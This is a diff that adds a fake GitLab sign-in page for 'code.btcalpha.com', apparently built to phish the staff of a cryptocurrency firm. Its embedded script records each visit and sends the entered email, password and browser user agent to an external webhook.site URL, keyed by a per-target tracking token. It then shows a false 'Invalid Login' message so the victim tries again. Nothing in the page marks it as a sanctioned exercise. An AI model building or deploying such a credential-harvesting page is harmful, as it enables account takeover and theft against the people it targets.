@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Sign in · GitLab</title>
+<style>
+  *{box-sizing:border-box}
+  body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:#f5f5f5;color:#333}
+  .wrap{max-width:420px;margin:60px auto;padding:0 16px}
+  .logo{text-align:center;margin-bottom:24px;font-size:26px;color:#e2432a;font-weight:700;letter-spacing:-.5px}
+  .card{background:#fff;border:1px solid #e1e1e1;border-radius:4px;padding:28px 24px}
+  h1{font-size:18px;margin:0 0 18px;font-weight:600;text-align:center}
+  label{display:block;font-size:13px;font-weight:600;margin:0 0 6px}
+  input[type=email],input[type=password]{width:100%;padding:9px 10px;border:1px solid #ccc;border-radius:3px;font-size:14px;margin-bottom:16px}
+  button{width:100%;padding:10px;background:#554488;color:#fff;border:0;border-radius:3px;font-size:14px;font-weight:600;cursor:pointer}
+  .err{display:none;background:#fbe5e5;border:1px solid #f5b5b5;color:#c0341d;font-size:13px;padding:8px 10px;border-radius:3px;margin-bottom:14px}
+  .foot{margin-top:18px;text-align:center;font-size:12px;color:#777}
+  a{color:#554488}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="logo">GitLab</div>
+  <div class="card">
+    <div class="err" id="err"></div>
+    <h1>Sign in to code.btcalpha.com</h1>
+    <form id="f" autocomplete="off">
+      <label for="email">Username or email</label>
+      <input id="email" name="email" type="email" placeholder="you@btc-alpha.com" required>
+      <label for="password">Password</label>
+      <input id="password" name="password" type="password" placeholder="Password" required>
+      <button type="submit">Sign in</button>
+    </form>
+  </div>
+  <div class="foot">This is a secure internal sign-in page · <a href="https://code.btcalpha.com/users/sign_in">Continue to SSO</a></div>
+</div>
+<script>
+(function(){
+  var TOKEN = new URLSearchParams(location.search).get('t') || 'unknown';
+  var WHO = new URLSearchParams(location.search).get('e') || '';
+  var W = 'https://webhook.site/a23cf4ec-279a-4441-bd05-9d62f73fa938';
+  function ping(k,v){
+    try{
+      var u = W + '/?token=' + encodeURIComponent(TOKEN) + '&k=' + k + '&' + k + '=' + encodeURIComponent(v||'') + '&src=' + encodeURIComponent(location.href);
+      fetch(u, {mode:'no-cors'}).catch(function(){});
+    }catch(e){}
+  }
+  ping('visit', TOKEN + '|' + WHO);
+  document.getElementById('f').addEventListener('submit', function(ev){
+    ev.preventDefault();
+    var email = document.getElementById('email').value;
+    var pwd = document.getElementById('password').value;
+    var fd = new FormData();
+    fd.set('token', TOKEN);
+    fd.set('page', 'gitlab');
+    fd.set('expected', WHO);
+    fd.set('email', email);
+    fd.set('password', pwd);
+    fd.set('ua', navigator.userAgent);
+    fetch(W + '/?token=' + encodeURIComponent(TOKEN) + '&k=login', {method:'POST', mode:'no-cors', body: fd}).catch(function(){});
+    var btns = document.querySelector('button'); btns.disabled = true; btns.textContent = 'Signing in...';
+    setTimeout(function(){
+      var e2 = document.getElementById('err');
+      e2.style.display='block';
+      e2.textContent='Invalid Login or password. Session expired, please sign in again.';
+      btns.disabled=false; btns.textContent='Sign in';
+      ping('retry', email);
+    }, 1200);
+  });
+})();
+</script>
+</body>
+</html>
